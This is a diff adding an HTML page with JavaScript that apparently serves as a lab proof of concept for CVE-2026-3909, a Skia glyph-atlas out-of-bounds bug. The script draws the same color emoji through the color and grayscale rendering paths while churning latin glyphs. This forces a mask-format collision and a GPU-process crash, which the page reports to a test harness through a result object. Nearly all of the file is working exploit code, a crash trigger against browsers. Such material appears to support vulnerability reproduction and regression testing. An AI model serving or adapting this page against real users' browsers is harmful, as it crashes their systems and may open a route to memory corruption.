@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>CVE-2026-3909 - stage 1: glyph mask-format collision (ARGB vs A8, same strike)</title>
+<style>
+  body { font-family: sans-serif; margin: 1em; }
+  .gray { filter: grayscale(1); }
+  #dom { font: 22px "Noto Color Emoji", "Segoe UI Emoji", sans-serif; }
+  pre { background: #f4f4f4; padding: .6em; }
+</style>
+<div id="dom">😀🎉🐍🦀 target glyphs</div>
+<canvas id="c" width="700" height="260"></canvas>
+<div id="bnr" style="font:700 30px monospace;background:#000;color:#fff;padding:6px;white-space:pre-wrap">C3909-RUNNING</div><pre id="log" style="font:14px monospace;white-space:pre-wrap"></pre>
+<script>
+// Stage 1 for CVE-2026-3909 (Skia atlas OOB; fix 0cab3e4ee3).
+//
+// Published PoC mechanism (upstream-poc/NOTES.md): feed ONE glyph entry under
+// TWO mask formats — the first slug kARGB, the second kA8 — so regenerateAtlas
+// reuses the entry's plot locator from the wrong atlas -> hasID() OOB
+// (plot 0x1f > fNumPlots 0x10), abort in the GPU process on Linux.
+//
+// Web adaptation (no Chromium source needed): the SAME color-emoji glyphs in
+// the SAME strike are rasterized through the COLOR path (ARGB atlas) on plain
+// frames and through the GRAYSCALE path (A8 atlas) when ctx.filter/ CSS
+// filter force grayscale rasterization, while an atlas-pressure stream
+// (rotating unique latin glyphs) forces regenerateAtlas to re-fetch the
+// collided entry. Detection: GPU-process abort (signal 6/SEGV) in harness
+// stderr, or context loss.
+
+const out = { frames: 0, errors: [], ctxLost: false };
+const cv = document.getElementById("c");
+const ctx = cv.getContext("2d");
+const dom = document.getElementById("dom");
+const LATIN = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
+const EMO = "😀🎉🐍🦀";
+
+function publish() {
+  window.__LAB_RESULT = {
+    stage: "crash",
+    cve: "CVE-2026-3909",
+    status: "completed",
+    frames: out.frames,
+    ctxLost: out.ctxLost,
+    errors: out.errors,
+    signals: { framesRun: out.frames, ctxLost: out.ctxLost, errors: out.errors.length },
+    // GPU-process abort is recorded by the harness via stderr/core, not here
+    vulnerableBehavior: out.ctxLost || out.errors.length > 0,
+    fixedBehavior: false,
+  };
+  document.getElementById("log").textContent = JSON.stringify(window.__LAB_RESULT, null, 2);
+  var b = document.getElementById("bnr"); if (b) b.textContent = "C3909 VB=" + window.__LAB_RESULT.vulnerableBehavior + " CTXLOST=" + window.__LAB_RESULT.ctxLost + " ERR=" + (window.__LAB_RESULT.errors||[]).join(";").slice(0,100);
+}
+cv.addEventListener("webglcontextlost", () => { out.ctxLost = true; });
+
+function frame(i) {
+  try {
+    // pressure: rotating unique glyphs -> atlas slots churn + regenerateAtlas
+    const off = (i * 23) % Math.max(1, LATIN.length - 40);
+    const win = LATIN.slice(off) + LATIN.slice(0, off);
+    ctx.filter = "none";
+    ctx.font = "18px sans-serif";
+    ctx.fillStyle = "#111";
+    ctx.fillText(win, 4, 24);
+
+    // SAME emoji glyphs, COLOR path (ARGB atlas entry)
+    ctx.font = "28px 'Noto Color Emoji', 'Segoe UI Emoji', sans-serif";
+    ctx.fillText(EMO + EMO, 4, 64);
+
+    // SAME emoji glyphs, GRAYSCALE path (A8 atlas entry) — the collision half
+    ctx.filter = "grayscale(1)";
+    ctx.fillText(EMO + EMO, 4, 104);
+    ctx.filter = "none";
+
+    // DOM side: color glyphs with CSS grayscale toggling (second consumer of
+    // the same strike entries while the compositor slug path regenerates)
+    dom.className = (i % 2 === 0) ? "gray" : "";
+    // rotate pressure at several sizes to evict plots
+    ctx.font = (10 + (i % 5) * 6) + "px sans-serif";
+    ctx.fillText(win.split("").reverse().join(""), 4, 150 + (i % 4) * 24);
+
+    out.frames = i + 1;
+    if (i < 500 && !out.ctxLost) requestAnimationFrame(() => frame(i + 1));
+    else publish();
+  } catch (e) {
+    out.errors.push(String(e).slice(0, 120));
+    publish();
+  }
+}
+requestAnimationFrame(() => frame(0));
+setTimeout(publish, 30000); // safety beacon if the GPU dies silently
+</script>
